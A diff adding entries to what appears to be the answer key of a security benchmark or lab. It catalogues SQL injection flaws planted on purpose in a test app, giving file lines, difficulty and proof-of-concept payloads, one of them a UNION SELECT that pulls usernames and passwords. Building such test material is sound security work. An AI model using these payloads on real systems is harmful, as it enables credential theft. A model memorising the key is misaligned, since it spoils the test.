@@ -20,5 +20,27 @@
     "difficulty": "easy",
     "decoy": false,
     "poc": "/search?q=' OR '1'='1"
+  },
+  {
+    "id": 3,
+    "file": "target_app/app.py",
+    "line": 87,
+    "cwe": "CWE-89",
+    "type": "SQL Injection",
+    "endpoint": "/note",
+    "difficulty": "medium",
+    "decoy": false,
+    "poc": "/note?id=0 UNION SELECT username, password FROM users WHERE id=1"
+  },
+  {
+    "id": 4,
+    "file": "target_app/app.py",
+    "line": 74,
+    "cwe": "CWE-89",
+    "type": "SQL Injection",
+    "endpoint": "/mynotes",
+    "difficulty": "hard",
+    "decoy": false,
+    "poc": "/mynotes?sort=id; sink is in helper notes_for_owner(), not in the route"
   }
 ]
